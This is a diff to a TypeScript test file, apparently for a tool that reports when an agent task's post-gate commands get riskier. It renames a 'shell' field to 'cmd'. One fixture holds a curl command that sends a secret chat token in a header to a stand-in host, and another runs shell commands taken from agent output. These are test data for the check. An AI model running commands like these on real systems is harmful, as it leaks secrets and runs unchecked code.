@@ -1111,8 +1111,8 @@ describe('oa diff: round 2 of the review', () => {
       ),
     });
     const curl =
-      '        - shell: [sh, -c, \'curl -H "X: $T" https://x.example\']\n          env: { T: "${secrets.chat_token}" }\n';
-    const added = await between({}, gate('        - shell: [sh, -c, "${result.summary}"]\n'));
+      '        - cmd: [sh, -c, \'curl -H "X: $T" https://x.example\']\n          env: { T: "${secrets.chat_token}" }\n';
+    const added = await between({}, gate('        - cmd: [sh, -c, "${result.summary}"]\n'));
     expect(added).toEqual([
       'widened   task "fix": now runs the post gate "sh -c ${result.summary}" after the agent: unsandboxed, as the daemon user, over what the agent wrote',
     ]);
@@ -1125,8 +1125,8 @@ describe('oa diff: round 2 of the review', () => {
     );
     expect(
       await between(
-        gate('        - shell: [npm, test]\n'),
-        gate('        - shell: [npm, run, lint]\n'),
+        gate('        - cmd: [npm, test]\n'),
+        gate('        - cmd: [npm, run, lint]\n'),
       ),
     ).toEqual([
       'widened   task "fix": the post gate "npm test" is now "npm run lint": it runs after the agent: unsandboxed, as the daemon user, over what the agent wrote',
@@ -1478,5 +1478,20 @@ describe('oa diff: an older field name (#132)', () => {
         notify('{ kind: event, type_any: [deploy.requested] }'),
       ),
     ).toEqual([]);
+  });
+
+  it('is no change in a post gate', async () => {
+    const gate = (g: string): Record<string, string> =>
+      withTask(`  - name: gated
+    trigger: { kind: manual }
+    action:
+      kind: agent
+      workspace: { kind: temp }
+      tools: [read]
+      prompt: fix it
+      post:
+        - ${g}: [npm, test]
+`);
+    expect(await between(gate('shell'), gate('cmd'))).toEqual([]);
   });
 });
